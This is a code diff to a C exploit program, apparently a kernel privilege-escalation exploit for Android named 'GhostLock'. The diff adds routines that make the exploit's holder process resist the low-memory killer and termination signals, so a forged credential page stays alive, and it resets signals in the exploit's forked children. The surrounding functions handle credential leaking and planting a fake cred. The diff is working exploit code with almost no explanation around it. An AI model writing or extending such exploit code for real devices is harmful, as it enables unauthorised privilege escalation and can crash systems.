@@ -2091,6 +2091,47 @@ static void *kill_dump_thread(void *x)
     return NULL;
 }
 
+/* The parked process is the fake cred page's lifetime (see hold_forever).
+ * Two best-effort guards keep it alive short of a deliberate SIGKILL:
+ *   - oom_score_adj -1000, the GhostLock victim's rule
+ *     (src/core/session/victim_process.cpp): lmkd must never select it;
+ *   - a new session, so a teardown that kills the Shizuku/UserService
+ *     process group does not reach it.
+ * SIGTERM/SIGHUP are ignored for the same reason.  Nothing here may fail the
+ * run: a refusal is logged and the run continues.  Called once at startup,
+ * before the exploit window; the exploit's children reset the dispositions
+ * at their fork sites (an ignored signal survives execve). */
+static void holder_protect(void)
+{
+    const char adj[] = "-1000";
+    int fd, adj_ok = 0, sid_ok;
+
+    fd = open("/proc/self/oom_score_adj", O_WRONLY | O_CLOEXEC);
+    if (fd >= 0)
+    {
+        adj_ok = write(fd, adj, sizeof(adj) - 1) == (ssize_t)(sizeof(adj) - 1);
+        close(fd);
+    }
+    sid_ok = setsid() >= 0;
+    if (!sid_ok)
+    {
+        /* Already a process-group leader: the group is ours already. */
+        (void)setpgid(0, 0);
+    }
+    signal(SIGTERM, SIG_IGN);
+    signal(SIGHUP, SIG_IGN);
+    logf("[+] holder: oom_score_adj=%s session=%s\n",
+         adj_ok ? "-1000" : "unchanged", sid_ok ? "detached" : "inherited");
+}
+
+/* A forked exploit child must not inherit the holder's ignored signals
+ * (ignored dispositions survive execve, including the handoff worker's). */
+static void child_restore_signals(void)
+{
+    signal(SIGTERM, SIG_DFL);
+    signal(SIGHUP, SIG_DFL);
+}
+
 static void park_forever(const char *why)
 {
     logf("[!] %s -- parking without reap (zombie held)\n", why);
@@ -2100,10 +2141,12 @@ static void park_forever(const char *why)
 }
 
 /* Success path for `fake`: the parked process keeps the reclaimed page alive
- * so the child's fake cred stays valid; a reboot is the cleanup. */
+ * so the child's fake cred stays valid.  This is the expected end state, not
+ * a fault: reboot is the only cleanup, and killing the holder risks a panic
+ * (the page it charges must outlive every stale reference). */
 static void hold_forever(void)
 {
-    logf("[+] done; fake cred page held by this process, reboot to clean\n");
+    logf("[+] done; fake cred page held by this process until reboot (expected)\n");
     fflush(stdout);
     for (;;)
         pause();
@@ -2936,6 +2979,7 @@ static unsigned long long preflight_once(void)
         close(tid_p[0]);
         close(timer_go[1]);
         setpgid(0, 0);
+        child_restore_signals();
         g_ready_w = ready_p[1];
         g_ack_r = ack_p[0];
         g_tid_w = tid_p[1];
@@ -3067,6 +3111,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         close(tid_p[0]);
         close(timer_go[1]);
         close(arm_p[0]);
+        child_restore_signals();
         g_ready_w = ready_p[1];
         g_ack_r = ack_p[0];
         g_tid_w = tid_p[1];
@@ -3703,6 +3748,7 @@ static unsigned long long leak_cred(unsigned char *raw,
             int g2, s2;
             char ch;
 
+            child_restore_signals();
             close(go[1]);
             close(st[0]);
             g2 = fcntl(go[0], F_DUPFD, 20);
@@ -4314,6 +4360,13 @@ int main(int argc, char **argv)
         vr_tag_clear = getenv("GHOSTLOCK_VRKO_TAG_CLEAR");
     g_vrko_mode = vrko_mode_parse(vr_tag_clear);
     mode = argi < argc ? argv[argi] : "";
+    /* This process becomes the parked holder after a hit; protect its
+     * lifetime before anything is planted (a startup-time action, outside
+     * the copy/walk window).  `wait` is this binary re-exec'd as the leak
+     * child (it execs /proc/self/exe ... wait): it is not the holder, and it
+     * must keep the default signal dispositions for the handoff worker. */
+    if (strcmp(mode, "wait"))
+        holder_protect();
     {
         const char *sw = getenv("TIMER_SPIN_WAKE");
 
